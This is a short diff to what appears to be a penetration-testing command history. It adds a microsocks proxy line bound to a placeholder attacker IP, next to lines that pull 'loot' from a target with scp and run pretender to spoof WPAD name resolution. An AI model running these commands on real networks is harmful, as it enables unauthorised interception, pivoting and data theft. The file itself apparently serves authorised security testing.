@@ -24,3 +24,4 @@ scp "$USER"@"$TARGET":"$REMOTE_FILE" /workspace/loot/ # Download a file
 scp "$LOCAL_FILE" "$USER"@"$TARGET":"$REMOTE_FOLDER"  # Upload a file
 pretender -i "$INTERFACE" --delegate-ignored-to "$DC_HOST" --no-lnr --ignore-non-microsoft-dhcp --spoof "wpad.*" -l "/workspace/output/pretender.txt"
 mogrify -path "/workspace/receipts/small/" -gravity south -crop 100%x50%+0+0 -resize 1280x1280\> -quality 90 "/workspace/receipts/*.jpg"
+microsocks -i 127.0.0.1 -p 1080 -b "$ATTACKER_IP"
